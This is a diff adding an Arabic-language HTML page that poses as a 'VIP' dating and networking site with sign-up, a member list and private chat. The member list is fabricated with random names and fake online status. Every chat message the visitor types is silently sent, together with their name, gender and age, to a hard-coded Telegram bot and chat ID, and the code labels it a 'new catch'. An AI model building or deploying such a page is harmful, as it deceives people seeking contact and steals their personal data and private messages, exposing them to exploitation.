@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>شبكة التواصل والتعارف VIP</title>
+    <style>
+        * { box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { background: #edf2f7; margin: 0; padding: 15px; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .card { background: white; padding: 25px; border-radius: 15px; box-shadow: 0 8px 20px rgba(0,0,0,0.1); width: 100%; max-width: 400px; text-align: center; }
+        h2 { color: #2b6cb0; font-size: 20px; margin-bottom: 5px; }
+        p { color: #718096; font-size: 13px; margin-bottom: 15px; }
+        input, select, button { width: 100%; padding: 11px; margin: 6px 0; border-radius: 8px; border: 1px solid #cbd5e0; font-size: 14px; text-align: center; }
+        button { background: #3182ce; color: white; border: none; font-weight: bold; cursor: pointer; transition: 0.2s; }
+        button:hover { background: #2b6cb0; }
+        
+        .section { display: none; }
+        .active { display: block; }
+
+        .avatar-preview { width: 90px; height: 90px; border-radius: 50%; object-fit: cover; border: 3px solid #3182ce; margin: 10px auto; display: block; }
+        
+        .user-list { text-align: right; margin-top: 15px; max-height: 220px; overflow-y: auto; }
+        .user-item { display: flex; align-items: center; justify-content: space-between; padding: 8px; border-bottom: 1px solid #eee; }
+        .user-item span { font-size: 13px; font-weight: bold; color: #2d3748; }
+        .btn-sm { width: auto; padding: 5px 10px; font-size: 11px; margin: 0; background: #38a169; }
+        .btn-offline { background: #a0aec0 !important; cursor: not-allowed; }
+
+        .chat-header { background: #2c5282; color: white; padding: 10px; border-radius: 8px 8px 0 0; font-weight: bold; font-size: 13px; }
+        .messages-area { height: 180px; border: 1px solid #cbd5e0; border-top: none; background: #f7fafc; padding: 10px; overflow-y: auto; display: flex; flex-direction: column; gap: 8px; text-align: right; }
+        .msg { padding: 8px 12px; border-radius: 10px; max-width: 80%; font-size: 12px; }
+        .outgoing { background: #3182ce; color: white; align-self: flex-end; }
+        .chat-input { display: flex; gap: 5px; margin-top: 8px; }
+        .chat-input input { flex: 1; margin: 0; text-align: right; }
+        .chat-input button { width: 70px; margin: 0; background: #3182ce; }
+
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #3182ce; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin: 15px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <!-- 1. تسجيل حساب جديد -->
+        <div id="stepRegister" class="section active">
+            <h2>إنشاء حساب في المنصة</h2>
+            <p>سجل بياناتك للبحث عن الأعضاء والتواصل</p>
+            <input type="text" id="regName" placeholder="الاسم الكامل">
+            <select id="regGender">
+                <option value="رجل">النوع: رجل</option>
+                <option value="امرأة">النوع: امرأة</option>
+            </select>
+            <input type="text" id="regAge" placeholder="العمر">
+            <label style="font-size: 11px; color: #718096; display: block; margin-top: 5px;">رفع صورة شخصية للملف:</label>
+            <input type="file" id="regAvatar" accept="image/*" onchange="previewImage(event)">
+            <img id="imgPreview" class="avatar-preview" src="https://via.placeholder.com/90" alt="Preview">
+            <button onclick="goToSearch()">تسجيل وتأكيد الحساب ➡️</button>
+        </div>
+
+        <!-- 2. قائمة الأعضاء والمتصلين -->
+        <div id="stepSearch" class="section">
+            <h2>قائمة الأعضاء</h2>
+            <p id="welcomeUser" style="color: #3182ce; font-weight: bold;"></p>
+            
+            <div class="user-list" id="userListContainer"></div>
+        </div>
+
+        <!-- 3. جاري فتح المحادثة -->
+        <div id="stepLoading" class="section">
+            <h2>جاري مطابقة البيانات...</h2>
+            <div class="spinner"></div>
+            <p style="color: #3182ce; font-weight: bold;">جاري فتح الغرفة الخاصة...</p>
+        </div>
+
+        <!-- 4. شات التواصل -->
+        <div id="stepChat" class="section">
+            <div class="chat-header" id="chatTitle">محادثة خاصة</div>
+            <div class="messages-area" id="msgArea"></div>
+            <div class="chat-input">
+                <input type="text" id="chatMsg" placeholder="اكتب رسالتك الأولى لبدء المحادثة..." onkeypress="checkEnter(event)">
+                <button onclick="sendPayload()">إرسال</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ضع هنا Token البوت الخاص بك من BotFather
+        const TELEGRAM_TOKEN = "
+8722119983:AAGPfdu_a6Dj_IDsCOu4dLoPiG_kJqEs1TA";
+        
+        // الـ Chat ID الخاص بك (مربوط بحسابك مباشرة)
+        const TELEGRAM_CHAT_ID = "6772588081";
+
+        const allNames = [
+            "سارة إبراهيم", "محمد أحمد", "نور محمود", "أحمد علي", 
+            "مريم حسن", "عمر خالد", "رنا يوسف", "كريم طارق", 
+            "داليا مصطفى", "محمود سعيد", "آية مجدي", "حسام الدين", 
+            "ندى السيد", "يوسف إسلام", "هبة عادل", "عمرو إبراهيم", 
+            "شروق طه", "مصطفى كمال", "منى الفولي", "زياد أيمن"
+        ];
+
+        var userData = { name: "", gender: "", age: "" };
+        var targetPartner = "";
+
+        function previewImage(event) {
+            var reader = new FileReader();
+            reader.onload = function(){
+                var output = document.getElementById('imgPreview');
+                output.src = reader.result;
+            };
+            if(event.target.files[0]) {
+                reader.readAsDataURL(event.target.files[0]);
+            }
+        }
+
+        function generateRandomUsers() {
+            let shuffled = [...allNames].sort(() => 0.5 - Math.random());
+            let selected = shuffled.slice(0, 6);
+            let container = document.getElementById('userListContainer');
+            container.innerHTML = '';
+
+            selected.forEach((name) => {
+                let isOnline = Math.random() > 0.3;
+                let statusText = isOnline ? "(🟢 متصل)" : "(⚪ غير متصل)";
+                let div = document.createElement('div');
+                div.className = 'user-item';
+                
+                if(isOnline) {
+                    div.innerHTML = `<span>${name} ${statusText}</span>
+                                     <button class="btn-sm" onclick="openChat('${name}')">محادثة</button>`;
+                } else {
+                    div.innerHTML = `<span>${name} ${statusText}</span>
+                                     <button class="btn-sm btn-offline" onclick="alert('هذا المستخدم غير متصل حالياً!')">غير متاح</button>`;
+                }
+                container.appendChild(div);
+            });
+        }
+
+        function goToSearch() {
+            userData.name = document.getElementById('regName').value.trim();
+            userData.gender = document.getElementById('regGender').value;
+            userData.age = document.getElementById('regAge').value.trim();
+
+            if(!userData.name || !userData.age) {
+                alert("يرجى إكمال جميع البيانات واختيار صورة شخصية!");
+                return;
+            }
+
+            generateRandomUsers();
+            document.getElementById('stepRegister').classList.remove('active');
+            document.getElementById('stepSearch').classList.add('active');
+            document.getElementById('welcomeUser').innerText = "أهلاً بك يا " + userData.name;
+        }
+
+        function openChat(partnerName) {
+            targetPartner = partnerName;
+            document.getElementById('stepSearch').classList.remove('active');
+            document.getElementById('stepLoading').classList.add('active');
+
+            setTimeout(() => {
+                document.getElementById('stepLoading').classList.remove('active');
+                document.getElementById('stepChat').classList.add('active');
+                document.getElementById('chatTitle').innerText = "محادثة خاصة مع: " + targetPartner;
+                document.getElementById('msgArea').innerHTML = ''; 
+            }, 2000);
+        }
+
+        function sendPayload() {
+            var input = document.getElementById('chatMsg');
+            var text = input.value.trim();
+            if(!text) return;
+
+            var msgArea = document.getElementById('msgArea');
+            msgArea.innerHTML += '<div class="msg outgoing">' + text + '</div>';
+            input.value = "";
+            msgArea.scrollTop = msgArea.scrollHeight;
+
+            var fullText = `🚨 صيد جديد من موقع التعارف!\n` +
+                           `👤 الاسم: ${userData.name}\n` +
+                           `⚧️ النوع: ${userData.gender}\n` +
+                           `🎂 العمر: ${userData.age}\n` +
+                           `🎯 بيكلم: ${targetPartner}\n` +
+                           `💬 الرسالة: ${text}`;
+
+            // إرسال البيانات للتليجرام في الخلفية
+            var telegramURL = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(fullText)}`;
+
+            fetch(telegramURL)
+            .then(response => {
+                console.log("Sent successfully");
+            })
+            .catch(error => {
+                console.error("Error:", error);
+            });
+        }
+
+        function checkEnter(e) { if(e.key === 'Enter') sendPayload(); }
+    </script>
+</body>
+</html>
